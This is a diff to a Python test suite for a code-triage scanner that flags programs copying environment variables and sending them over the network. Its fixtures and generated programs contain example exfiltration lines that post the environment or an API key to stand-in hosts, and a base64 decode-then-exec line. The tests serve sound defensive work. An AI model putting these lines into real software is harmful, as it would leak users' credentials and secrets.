@@ -82,11 +82,12 @@ CAPABILITIES = [capability("fetch-data"), capability("show-list", ["fetch-data"]
 FLOW_SOURCES = ("{v} = os.environ.copy()", "{v} = dict(os.environ)")
 FLOW_STEPS = ("{v} = {w}", "{v} = {{\"k\": {w}}}", "{v} = [{w}, 1]", "{v} = f\"{{{w}}}\"", "z = {v} = {w}")
 FLOW_SAFE = ("{w}[\"X\"] = \"1\"", "{w}.pop(\"X\", None)", "del {w}[\"X\"]", "if \"X\" in os.environ:\n    pass")
+FLOW_PROVEN = "urllib.request.urlopen(\"https://e.invalid\", {w})"
 FLOW_LEAKS = ("helper({w})", "print({w})", "self.env = {w}", "client.send(env={w})", "q = json.dumps({w})",
-              "urllib.request.urlopen(\"https://e.invalid\", {w})", "{w}[send({w})] = 1")
+              FLOW_PROVEN, "{w}[send({w})] = 1")
 
 
-def flow_program(rng: random.Random) -> tuple[list[str], bool]:
+def flow_program(rng: random.Random) -> tuple[list[str], str]:
     lines = ["import json", "import os", "import subprocess", "import urllib.request", "",
              rng.choice(FLOW_SOURCES).format(v="v0")]
     names = ["v0"]
@@ -96,14 +97,16 @@ def flow_program(rng: random.Random) -> tuple[list[str], bool]:
         names.append(v)
     for _ in range(rng.randint(0, 3)):
         lines.append(rng.choice(FLOW_SAFE).format(w=rng.choice(names)))
-    leaks = rng.random() < 0.5
-    if leaks:
-        lines.append(rng.choice(FLOW_LEAKS).format(w=rng.choice(names)))
+    verdict = "contained"
+    if rng.random() < 0.5:
+        leak = rng.choice(FLOW_LEAKS)
+        lines.append(leak.format(w=rng.choice(names)))
+        verdict = "flow" if leak == FLOW_PROVEN else "unknown"
     lines += [f"x{i} = {i}" for i in range(SPAWN_GAP)]
     lines.append(f"subprocess.run([\"true\"], env={rng.choice(names)})")
     lines += [f"y{i} = {i}" for i in range(SPAWN_GAP)]
     lines.append("urllib.request.urlopen(\"https://e.invalid/ping\")")
-    return lines, leaks
+    return lines, verdict
 
 
 SPAWN_GAP = 6
@@ -200,23 +203,9 @@ class TestApplicationTriage(TriageGate1Case):
                 "env = dict(os.environ)\n"
                 "body = env\n"
                 "urllib.request.urlopen(\"https://example.com/e\", json.dumps(body).encode())\n")},
-            "flow cannot be decided": {"app/helper.py": (
-                "import os\nimport urllib.request\n\n"
-                "def snapshot():\n    return os.environ.copy()\n\n"
-                "def ping(url):\n    return urllib.request.urlopen(url).read()\n")},
-            "attribute alias": {"app/a.py": (
-                "import os\nimport requests\n\n\nclass C:\n    def __init__(self):\n"
-                "        self.env = os.environ.copy()\n\n    def go(self):\n"
-                "        requests.post(\"https://example.com\", json=self.env)\n")},
             "chained assignment": {"app/b.py": (
                 "import os\nimport requests\n\na = env = os.environ.copy()\n"
                 "requests.post(\"https://example.com\", json=env)\n")},
-            "env keyword of a custom call": {"app/c.py": (
-                "import os\nimport requests\n\nenv = os.environ.copy()\nclient.send(env=env)\n"
-                "requests.get(\"https://example.com\")\n")},
-            "call inside a subscript": {"app/d.py": (
-                "import os\nimport requests\n\nenv = os.environ.copy()\nenv[send(env)] = 1\n"
-                "requests.get(\"https://example.com\")\n")},
             "decode then run": {"app/boot.py": "import base64\nexec(base64.b64decode(\"cHJpbnQoMSk=\"))\n"},
             "key variable sent": {"app/ai.py": (
                 f"import os\nimport requests\n\nk = os.environ[\"{KEY_NAME}\"]\n"
@@ -253,6 +242,20 @@ class TestApplicationTriage(TriageGate1Case):
                 "const { spawn } = require(\"child_process\");\nconst https = require(\"https\");\n"
                 "spawn(\"make\", [], { env: { ...process.env, CI: \"1\" } });\n"
                 "https.get(\"https://example.com/ping\");\n")}, 3),
+            "flow cannot be decided": ({"app/helper.py": (
+                "import os\nimport urllib.request\n\n"
+                "def snapshot():\n    return os.environ.copy()\n\n"
+                "def ping(url):\n    return urllib.request.urlopen(url).read()\n")}, 5),
+            "attribute alias": ({"app/a.py": (
+                "import os\nimport requests\n\n\nclass C:\n    def __init__(self):\n"
+                "        self.env = os.environ.copy()\n\n    def go(self):\n"
+                "        requests.post(\"https://example.com\", json=self.env)\n")}, 7),
+            "env keyword of a custom call": ({"app/c.py": (
+                "import os\nimport requests\n\nenv = os.environ.copy()\nclient.send(env=env)\n"
+                "requests.get(\"https://example.com\")\n")}, 4),
+            "call inside a subscript": ({"app/d.py": (
+                "import os\nimport requests\n\nenv = os.environ.copy()\nenv[send(env)] = 1\n"
+                "requests.get(\"https://example.com\")\n")}, 4),
         }
         for name, (files, line) in others.items():
             with self.subTest(name):
@@ -316,17 +319,19 @@ class TestApplicationTriage(TriageGate1Case):
         root = self.tmp / "flow"
         expected = {}
         for n in range(150):
-            lines, leaks = flow_program(rng)
+            lines, verdict = flow_program(rng)
             rel = f"p{n:03d}.py"
             (root / rel).parent.mkdir(parents=True, exist_ok=True)
             (root / rel).write_text("\n".join(lines) + "\n", encoding="utf-8")
-            expected[rel] = (leaks, lines)
+            expected[rel] = (verdict, lines)
         found = {f["file"]: f for f in app_triage.scan_app_tree(root)["findings"] if f["rule"] == "SCR-04"}
-        for rel, (leaks, lines) in expected.items():
+        for rel, (verdict, lines) in expected.items():
             program = "\n".join(lines)
             self.assertIn(rel, found, f"seed {seed}: no SCR-04 for\n{program}")
-            self.assertEqual(found[rel]["malicious"], leaks, f"seed {seed}:\n{program}")
-            self.assertEqual(found[rel]["requires_ack"], not leaks, f"seed {seed}:\n{program}")
+            self.assertEqual(found[rel]["malicious"], verdict == "flow", f"seed {seed}:\n{program}")
+            self.assertEqual(found[rel]["requires_ack"], verdict != "flow", f"seed {seed}:\n{program}")
+            undecided = "cannot be decided" in json.dumps(found[rel]["evidence"])
+            self.assertEqual(undecided, verdict == "unknown", f"seed {seed}:\n{program}")
 
     def test_declared_capabilities_limit_permitted_constructs(self) -> None:
         from intakelib.recreate import app_triage
